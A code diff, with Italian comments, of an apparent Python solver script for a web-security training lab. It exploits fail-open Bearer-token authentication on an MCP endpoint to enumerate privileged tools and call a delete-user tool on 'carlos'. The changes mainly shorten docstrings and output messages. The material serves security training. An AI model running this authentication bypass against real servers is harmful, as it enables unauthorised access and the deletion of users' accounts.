@@ -105,14 +105,7 @@ def rpc_tools_call(name, arguments, rid=3):
 
 
 def find_tool(tools, keywords, required_params=None):
-    """Individua il tool più adatto cercando le keyword nel nome/descrizione e
-    verificando (se richiesto) che lo schema esponga certi parametri, invece di
-    fare affidamento su un nome di tool hardcoded.
-
-    tools: lista di oggetti tool da tools/list (ognuno con name/description/inputSchema).
-    keywords: termini (case-insensitive) da cercare in nome e descrizione.
-    required_params: parametri che lo schema del tool deve esporre, se indicati.
-    """
+    """Seleziona il tool più adatto da tools/list per keyword e parametri richiesti."""
     keywords = [k.lower() for k in keywords]
     required_params = required_params or []
     candidates = []
@@ -137,7 +130,7 @@ def find_tool(tools, keywords, required_params=None):
     best_score = candidates[0][0]
     best = sorted(name for score, name in candidates if score == best_score)
     if len(best) > 1:
-        print(f"    [!] Più tool candidati a pari punteggio: {best} -> uso '{best[0]}'")
+        print(f"    [!] Più candidati ({best}), selezionato '{best[0]}'")
     return best[0]
 
 
@@ -155,34 +148,28 @@ def main():
     s = requests.Session()
 
     # Passo 1: autenticazione web e recupero della API key di riferimento.
-    print("[*] Login web come", args.user, "e lettura API key ...")
     web_login(s, base, args.user, args.password)
     valid_key = read_api_key(s, base)
-    print(f"    API key valida di {args.user}: {valid_key}")
+    print(f"[*] Utente '{args.user}', API key valida: {valid_key}")
 
-    # Passo 2: verifica del comportamento fail-open confrontando tre stati di autenticazione.
-    print("\n[*] Prova del fail-open su initialize:")
+    # Passo 2: verifica del comportamento fail-open confrontando tre stati di auth.
     r_none, _ = mcp(s, base, rpc_initialize(), auth=None)
     r_valid, _ = mcp(s, base, rpc_initialize(), auth=valid_key)
     r_inval, _ = mcp(s, base, rpc_initialize(), auth=INVALID_TOKEN)
-    print(
-        f"    a) senza token      -> HTTP {r_none.status_code}  (atteso 401, rifiutato)"
-    )
-    print(f"    b) API key valida   -> HTTP {r_valid.status_code}  (normale)")
-    print(
-        f"    c) token INVALIDO   -> HTTP {r_inval.status_code}  (se 200 = FAIL OPEN)"
-    )
+    print("[*] Test Bearer token su initialize:")
+    print(f"    nessun token   -> HTTP {r_none.status_code}")
+    print(f"    token valido   -> HTTP {r_valid.status_code}")
+    print(f"    token invalido -> HTTP {r_inval.status_code}")
 
     if r_inval.status_code != 200:
-        print("[!] Il token invalido non è stato accettato — fail-open non confermato.")
+        print("[!] Token invalido rifiutato: fail-open non confermato.")
         return
 
-    # Passo 3: enumerazione dei tool esposti con il token non valido e individuazione
-    # dinamica di quelli riservati (niente nomi hardcoded).
+    # Passo 3: enumerazione dei tool esposti con il token non valido.
     _, tools_resp = mcp(s, base, rpc_tools_list(), auth=INVALID_TOKEN)
     tools = tools_resp.get("result", {}).get("tools", [])
     names = [t["name"] for t in tools]
-    print(f"\n[+] Tool visibili col token invalido: {names}")
+    print(f"[+] Fail-open confermato, tool visibili: {names}")
 
     list_tool = None
     try:
@@ -192,27 +179,22 @@ def main():
     delete_tool = find_tool(
         tools, ["delete", "remove", "user"], required_params=["username"]
     )
-    print(
-        f"    -> tool staff individuati: list='{list_tool}' delete='{delete_tool}' "
-        "-> fail-open confermato."
-    )
+    print(f"    tool staff individuati: list='{list_tool}', delete='{delete_tool}'")
 
     # Passo 4: rimozione dell'utente target tramite il tool riservato.
-    print(f"\n[*] {delete_tool}(carlos) con il token INVALIDO ...")
     _, res = mcp(
         s,
         base,
         rpc_tools_call(delete_tool, {"username": "carlos"}, rid=4),
         auth=INVALID_TOKEN,
     )
-    print(f"    risposta del tool: {tool_text(res)}")
+    print(f"[*] {delete_tool}('carlos') -> {tool_text(res)}")
 
     status = lab_status(s, base)
-    print(f"[+] Stato del lab: {status}")
     if status == "solved":
-        print("\n==> LAB 4 RISOLTO: carlos eliminato con un token non valido.")
+        print("[+] carlos eliminato -> LAB 4 RISOLTO")
     else:
-        print("\n[!] Lab non ancora 'solved' — verifica manualmente.")
+        print(f"[!] Stato lab: {status}")
 
 
 if __name__ == "__main__":
